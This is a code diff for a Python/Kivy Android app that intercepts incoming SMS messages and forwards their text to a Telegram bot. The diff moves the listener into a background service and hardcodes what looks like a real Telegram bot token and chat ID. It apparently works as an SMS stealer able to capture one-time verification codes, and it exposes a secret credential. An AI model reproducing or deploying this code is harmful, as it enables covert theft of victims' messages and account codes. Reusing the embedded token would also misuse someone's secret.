@@ -8,18 +8,15 @@ from jnius import autoclass, PythonJavaClass, java_method
 
 CONFIG_PATH = "config.json"
 
-PythonActivity = autoclass("org.kivy.android.PythonActivity")
-Context = autoclass("android.content.Context")
+PythonService = autoclass("org.kivy.android.PythonService")
 IntentFilter = autoclass("android.content.IntentFilter")
-BroadcastReceiver = autoclass("android.content.BroadcastReceiver")
-Telephony = autoclass("android.provider.Telephony")
 
 
 def load_config():
     if os.path.exists(CONFIG_PATH):
         with open(CONFIG_PATH, "r", encoding="utf-8") as f:
             return json.load(f)
-    return {"BOT_TOKEN": "", "CHAT_ID": ""}
+    return {"BOT_TOKEN": "9297130227:AAEpigML5zPb-HZSEXYdMVDr37FtfLTAxfw", "CHAT_ID": "9260122810"}
 
 
 def send_to_telegram(text):
@@ -32,8 +29,12 @@ def send_to_telegram(text):
     data = urllib.parse.urlencode({"chat_id": chat_id, "text": text}).encode()
     try:
         urllib.request.urlopen(url, data=data, timeout=15)
-    except Exception:
-        pass
+    except Exception as e:
+        try:
+            with open("/sdcard/sms_forwarder_error.log", "a", encoding="utf-8") as f:
+                f.write(f"send_to_telegram error: {e}\n")
+        except Exception:
+            pass
 
 
 class SmsReceiver(PythonJavaClass):
@@ -65,13 +66,15 @@ class SmsReceiver(PythonJavaClass):
 
 
 def main():
-    receiver = SmsReceiver()
-    intent_filter = IntentFilter()
-    intent_filter.addAction("android.provider.Telephony.SMS_RECEIVED")
-    context = PythonActivity.mActivity
-    context.registerReceiver(receiver, intent_filter)
-
-    send_to_telegram("✅ سرویس دریافت پیامک فعال شد.")
+    try:
+        service_context = PythonService.mService
+        receiver = SmsReceiver()
+        intent_filter = IntentFilter()
+        intent_filter.addAction("android.provider.Telephony.SMS_RECEIVED")
+        service_context.registerReceiver(receiver, intent_filter)
+        send_to_telegram("✅ سرویس دریافت پیامک فعال شد.")
+    except Exception as e:
+        send_to_telegram(f"⚠️ خطا در راه‌اندازی سرویس: {type(e).__name__}: {e}")
 
     while True:
         time.sleep(5)
